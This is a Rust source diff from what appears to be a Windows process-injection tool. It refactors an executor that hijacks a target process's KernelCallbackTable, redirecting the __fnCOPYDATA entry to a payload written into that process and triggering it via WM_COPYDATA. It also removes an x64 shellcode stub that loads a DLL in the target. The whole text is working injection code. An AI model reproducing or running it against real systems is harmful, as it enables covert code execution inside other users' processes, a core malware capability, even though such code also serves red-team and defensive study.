@@ -1,10 +1,9 @@
 use std::ffi::c_void;
 
 use windows::{Wdk::System::Threading::ProcessBasicInformation, Win32::{Foundation::{LPARAM, WPARAM}, System::{DataExchange::COPYDATASTRUCT, Threading::PROCESS_BASIC_INFORMATION}, UI::WindowsAndMessaging::WM_COPYDATA}};
-use dynasmrt::{dynasm, DynasmApi};
-use crate::{utils::to_wide, wrappers::{AllocatedMemory, HandleWrapper as _, Peb, RemoteAllocator as _, RemoteProcess}};
+use crate::{payload::Payload, utils::to_wide, wrappers::{ HandleWrapper as _, Peb, RemoteAllocator as _, RemoteProcess}};
 
-use super::ExecutionMethod;
+use super::Executor;
 
 #[repr(C)]
 #[derive(Debug, Clone, Copy)]
@@ -142,11 +141,10 @@ pub struct KernelCallbackTable {
 
 pub struct KernelCallbackTableExecutor;
 
-impl ExecutionMethod for KernelCallbackTableExecutor {
+impl Executor for KernelCallbackTableExecutor {
     fn execute(
-        remote_process: &RemoteProcess,
-        inject_func_addr: usize,
-        dll_path_mem_alloc: &AllocatedMemory,
+        remote_process: &mut RemoteProcess,
+        payload: Box<dyn Payload>
     ) -> Result<(), Box<dyn std::error::Error>> {
         let pbi = remote_process.query_info::<PROCESS_BASIC_INFORMATION>(ProcessBasicInformation)?;
 
@@ -159,14 +157,8 @@ impl ExecutionMethod for KernelCallbackTableExecutor {
             remote_process.read_struct(peb.kernel_callback_table_union.kernel_callback_table)?
         };
 
-        let stub = build_shcode(
-            dll_path_mem_alloc.as_ptr() as u64,
-            inject_func_addr as u64,
-        )?;
-        let shellcode_alloc = remote_process.alloc(stub.len(), true)?;
-        shellcode_alloc.write(&stub)?;
-
-        kct.__fnCOPYDATA = shellcode_alloc.as_ptr() as usize;
+        let prepared_payload = payload.prepare(remote_process)?;
+        kct.__fnCOPYDATA = prepared_payload.consume() as usize;
         let newkct_alloc = remote_process.alloc(std::mem::size_of::<KernelCallbackTable>(), true)?;
         newkct_alloc.write_struct(&kct)?;
 
@@ -195,28 +187,4 @@ impl ExecutionMethod for KernelCallbackTableExecutor {
 
         Ok(())
     }
-}
-
-fn build_shcode(
-    dll_path_ptr: u64,
-    inject_func_ptr: u64,
-) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
-    let mut ops: dynasmrt::Assembler<dynasmrt::x64::X64Relocation> = dynasmrt::x64::Assembler::new()?;
-
-    dynasm!(ops
-        ; .arch x64
-        ; sub rsp, 0x28
-
-        ; mov rcx, QWORD dll_path_ptr as i64  // inject
-        ; mov rax, QWORD inject_func_ptr as i64
-        ; call rax
-
-        ; add rsp, 0x28
-
-        ; ret
-    );
-
-    let buf = ops.finalize().unwrap();
-    println!("{:#04X?}, length: {}", buf.to_vec(), buf.to_vec().len());
-    Ok(buf.to_vec())
 }
